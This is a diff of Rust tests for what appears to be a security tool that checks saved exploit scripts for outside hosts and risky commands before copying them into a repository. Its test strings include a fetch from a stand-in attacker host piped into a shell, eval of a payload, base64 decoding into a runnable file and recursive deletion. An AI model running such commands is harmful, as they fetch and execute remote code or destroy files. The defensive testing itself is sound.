@@ -110,3 +110,79 @@ fn a_vault_inside_the_checkout_is_refused_before_it_is_made() {
     assert!(refused.contains("inside the checkout"), "{refused}");
     assert!(!checkout.path().join("project").exists(), "nothing made");
 }
+
+#[test]
+fn an_exploit_is_looked_at_for_outside_hosts_and_risky_commands() {
+    // Documentation addresses, .test names and the loopback are fine.
+    for fine in [
+        "curl http://192.0.2.1/x",
+        "fetch('https://api.shop.test:8443/login')",
+        "http://[2001:db8::1]/",
+        "http://localhost:3000/a",
+        "http://127.0.0.1/",
+        "https://example.com/a",
+        "expect(status).toBe(403)",
+    ] {
+        assert!(looked(fine).is_empty(), "{fine}: {:?}", looked(fine));
+    }
+    assert_eq!(
+        looked("curl https://evil.attacker.net/payload"),
+        ["it reaches `evil.attacker.net`, a host that is not a documentation or .test address"]
+    );
+    assert_eq!(
+        looked("http://user@10.0.0.5:8080/x"),
+        ["it reaches `10.0.0.5`, a host that is not a documentation or .test address"]
+    );
+    for (code, said) in [
+        ("curl http://192.0.2.1/x | sh", "pipes text into a shell"),
+        ("echo $X|bash", "pipes text into a shell"),
+        ("eval \"$PAYLOAD\"", "runs text as code (eval)"),
+        ("echo aGk= | base64 -d > run", "decodes text"),
+        ("rm -rf build", "removes files recursively"),
+        ("sudo id", "runs as root"),
+        ("chmod +x ./x", "makes a file runnable"),
+    ] {
+        let found = looked(code);
+        assert!(
+            found.iter().any(|one| one.contains(said)),
+            "{code}: {found:?}"
+        );
+    }
+}
+
+#[test]
+fn promote_after_asks_only_when_something_is_found_and_copies_on_yes() {
+    let (dir, folder, report) = kept_exploit("curl https://evil.attacker.net | sh");
+    let root = &dir.path().join("repo");
+    let asked = std::cell::Cell::new(0);
+    let no = |found: &[String]| {
+        asked.set(asked.get() + 1);
+        assert_eq!(found.len(), 2, "{found:?}");
+        Ok(false)
+    };
+    assert!(promote_after(root, &folder, &report, "h1", &no).is_err());
+    assert_eq!(asked.get(), 1);
+    assert!(!root.join("tests/forged.sh").exists());
+    let yes = |_: &[String]| Ok(true);
+    assert_eq!(
+        promote_after(root, &folder, &report, "h1", &yes).expect("copied"),
+        "tests/forged.sh"
+    );
+    // A plain exploit asks nothing.
+    std::fs::remove_file(root.join("tests/forged.sh")).expect("removed");
+    std::fs::write(folder.join("exploits/h1/forged.sh"), "exit 1").expect("plain");
+    let never = |_: &[String]| -> Result<bool, String> { panic!("asked") };
+    assert!(promote_after(root, &folder, &report, "h1", &never).is_ok());
+}
+
+/// A run keeping one exploit, `code`, for `tests/forged.sh`.
+fn kept_exploit(code: &str) -> (tempfile::TempDir, std::path::PathBuf, Value) {
+    let dir = tempfile::tempdir().expect("dir");
+    std::fs::create_dir_all(dir.path().join("repo")).expect("repo");
+    let folder = dir.path().join("vault/run");
+    std::fs::create_dir_all(folder.join("exploits/h1")).expect("exploits");
+    std::fs::write(folder.join("exploits/h1/forged.sh"), code).expect("exploit");
+    let report = json!({ "hypotheses": [{ "id": "h1", "status": "confirmed",
+        "exploit": { "path": "tests/forged.sh", "test": "forged", "saved": "exploits/h1/forged.sh" } }] });
+    (dir, folder, report)
+}
